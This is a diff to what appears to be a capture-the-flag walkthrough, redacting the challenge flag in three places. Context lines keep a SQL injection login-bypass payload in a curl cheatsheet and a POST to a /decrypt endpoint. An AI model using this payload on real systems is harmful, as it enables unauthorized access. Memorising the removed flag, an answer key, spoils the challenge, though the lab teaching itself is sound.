@@ -179,7 +179,7 @@ curl -s -m 10 -b /tmp/ck.txt -H "Content-Type: application/json" -X POST \
 Expected output:
 
 ```json
-{"decrypted":"safctf{7877e854c9f06a8362af26ee280a6574}","success":true}
+{"decrypted":"safctf{REDACTED}","success":true}
 ```
 
 **What to look for:** the `decrypted` field holds the flag.
@@ -201,7 +201,7 @@ Two ways to get the same value:
 
 - Decode from the `/decrypt` response:
   ```
-  safctf{7877e854c9f06a8362af26ee280a6574}
+  safctf{REDACTED}
   ```
 - Or read it in the vault after it is revealed in the browser.
 
@@ -248,7 +248,7 @@ mobile apps, JavaScript bundles, and firmware routinely ship API keys and passwo
 - Chain bugs: SQLi to get in, then a leaked key + `/decrypt` to finish.
 - Cheatsheet:
   `curl -s -X POST --data-urlencode "username=admin'OR'1'='1" --data-urlencode "password=x" -c /tmp/ck.txt http://TARGET/login`
-- **Flag:** `safctf{7877e854c9f06a8362af26ee280a6574}`
+- **Flag:** `safctf{REDACTED}`
 
 You just chained two "small" mistakes into a full compromise — that is exactly how real
 breaches happen.
